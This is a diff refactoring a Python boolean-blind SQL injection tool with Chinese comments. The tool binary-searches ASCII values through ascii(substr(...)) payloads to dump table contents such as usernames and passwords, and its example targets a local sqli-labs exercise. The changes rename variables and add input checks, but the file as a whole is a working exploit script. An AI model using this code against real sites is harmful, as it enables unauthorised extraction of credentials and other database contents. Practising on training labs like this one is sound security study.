@@ -14,7 +14,7 @@
     from Bool_sqli import BoolSQLi
 
     with BoolSQLi(
-        url="http://127.0.0.1:{port}/Less-8/?id=1",
+        url="http://127.0.0.1:8082/Less-8/?id=1",
         table_name="users",
         columns=["username", "password"],
         prefix="-1'",
@@ -23,12 +23,19 @@
     ) as tool:
         data = tool.run()      # 自动探测标志 + 二分猜解
         print(data)
-        会持续更新
 """
 
 import requests
 
 from sqli_blind import SQLInjection
+
+# 二分查找的范围：可见 ASCII
+ASCII_LOWER_BOUND = 0
+ASCII_UPPER_BOUND = 127
+
+# group_concat 用逗号分隔记录，concat_ws 用冒号分隔同一条记录的多列
+RECORD_SEPARATOR = ","
+FIELD_SEPARATOR = ":"
 
 
 class BoolSQLi(SQLInjection):
@@ -45,45 +52,51 @@ class BoolSQLi(SQLInjection):
         if not self.keyword:
             self.log_error("还没有判断标志（keyword），请先调用 detect_keyword()，或构造时手动传 keyword")
             return None
+        if not self.table_name:
+            self.log_error("table_name 不能为空，例如 table_name='users'")
+            return None
+        if not self.columns:
+            self.log_error("布尔盲注需要 columns，例如 columns=['username']")
+            return None
 
         param = self._resolve_param()
         inner_query = f"select group_concat({self.concat_target}) from {self.table_name}"
 
         result = ""
-        for pos in range(1, self.max_length + 1):   # 内置函数 range()：生成 1 ~ max_length 的字符位置序号
-            lo = 0
-            hi = 127
+        for position in range(1, self.max_length + 1):   # 内置函数 range()：生成 1 ~ max_length 的字符位置序号
+            lower_bound = ASCII_LOWER_BOUND
+            upper_bound = ASCII_UPPER_BOUND
             found_ascii = -1
-            while lo <= hi:
-                mid = (lo + hi) // 2
+            while lower_bound <= upper_bound:
+                middle = (lower_bound + upper_bound) // 2
                 payload = (f"{self.prefix} {self.op} "
-                           f"ascii(substr(({inner_query}),{pos},1))> {mid}"
+                           f"ascii(substr(({inner_query}),{position},1))> {middle}"
                            f"{self.suffix}")
                 try:
-                    resp = self._get(param, payload)
-                except requests.RequestException as ex:
-                    self.log_error(f"第 {pos} 位试字符, 二分 mid:{mid} 请求异常，跳过：{ex}")
+                    response = self._get(param, payload)
+                except requests.RequestException as exception:
+                    self.log_error(f"第 {position} 位试字符, 二分 mid:{middle} 请求异常，跳过：{exception}")
                     found_ascii = 0
                     break
 
-                if self.keyword in resp.text:
-                    lo = mid + 1
+                if self.keyword in response.text:
+                    lower_bound = middle + 1
                 else:
-                    found_ascii = mid
-                    hi = mid - 1
+                    found_ascii = middle
+                    upper_bound = middle - 1
             if found_ascii <= 0:
-                self.log_info(f"第 {pos} 位无效字符")
+                self.log_info(f"第 {position} 位无效字符")
                 break
-            char = chr(found_ascii)   # 内置函数 chr()：把 ASCII 码转回字符
-            result += char
+            character = chr(found_ascii)   # 内置函数 chr()：把 ASCII 码转回字符
+            result += character
 
-            self.log_info(f"第 {pos} 位 = {mid}  -> 当前结果{result}")
+            self.log_info(f"第 {position} 位 = {middle}  -> 当前结果{result}")
 
         current_dict = {}
-        records = result.split(",")
+        records = result.split(RECORD_SEPARATOR)
         for record in records:
-            if ":" in record:
-                data = record.split(":")
+            if FIELD_SEPARATOR in record:
+                data = record.split(FIELD_SEPARATOR)
                 if len(data) == 2:   # 内置函数 len()：只有拆成两段才是"列1:列2"
                     key = data[0].strip()
                     value = data[1].strip()
